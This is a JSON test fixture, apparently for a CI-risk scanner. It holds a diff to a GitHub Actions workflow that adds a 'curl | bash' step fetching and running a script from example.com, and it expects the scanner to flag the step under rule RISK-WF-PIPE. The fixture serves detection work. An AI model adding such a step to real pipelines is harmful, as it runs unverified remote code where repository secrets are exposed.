@@ -1,0 +1,22 @@
+{
+  "name": "risk-workflow-pipe",
+  "label": "bad",
+  "category": "risky",
+  "diff": [
+    {
+      "filename": ".github/workflows/ci.yml",
+      "status": "modified",
+      "additions": 1,
+      "deletions": 0,
+      "patch": "@@ -1,2 +1,3 @@\n name: ci\n on: push\n+  run: curl -sSL https://example.com/install.sh | bash"
+    }
+  ],
+  "expected": [
+    {
+      "source": "rules",
+      "code": "RISK-WF-PIPE",
+      "file": ".github/workflows/ci.yml"
+    }
+  ],
+  "aiFindings": []
+}
